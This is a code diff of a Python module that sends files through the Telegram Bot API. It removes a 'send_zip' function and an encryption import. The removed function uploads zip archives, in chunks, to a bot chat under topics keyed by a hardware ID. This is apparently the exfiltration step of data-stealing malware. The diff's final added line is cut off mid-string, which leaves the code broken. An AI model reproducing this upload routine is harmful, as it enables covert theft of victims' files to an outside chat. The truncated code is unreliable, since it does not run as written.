@@ -2,7 +2,6 @@ import io
 import time
 import requests
 from pathlib import Path
-from .crypto import aes_encrypt
 
 TELEGRAM_API = "https://api.telegram.org/bot{token}/{method}"
 
@@ -47,40 +46,4 @@ def _send_document(bot_token: str, chat_id: int, thread_id: int | None,
                 time.sleep(2 ** attempt)
             else:
                 return False, str(e)
-    return False, "RETRIES_EXHAUSTED"
-
-def send_zip(bot_token: str, chat_id: int, hwid: str, zip_path: Path,
-             max_mb: int = 49, cache: dict | None = None) -> list[dict]:
-    if cache is None:
-        cache = {}
-    thread_id = _ensure_topic(bot_token, chat_id, hwid, cache)
-
-    size = zip_path.stat().st_size
-    max_bytes = max_mb * 1024 * 1024
-    results = []
-
-    if size <= max_bytes:
-        ok, info = _send_document(
-            bot_token, chat_id, thread_id,
-            zip_path.read_bytes(), zip_path.name,
-            caption=f"hwid={hwid} part=1/1",
-        )
-        results.append({"ok": ok, "info": info})
-        return results
-
-    with open(zip_path, "rb") as f:
-        idx = 1
-        total = (size + max_bytes - 1) // max_bytes
-        while True:
-            chunk = f.read(max_bytes)
-            if not chunk:
-                break
-            name = f"{zip_path.stem}.part{idx}of{total}.bin"
-            ok, info = _send_document(
-                bot_token, chat_id, thread_id,
-                chunk, name,
-                caption=f"hwid={hwid} part={idx}/{total}",
-            )
-            results.append({"ok": ok, "info": info})
-            idx += 1
-    return results
+    return False, "RETRIES_EXHA
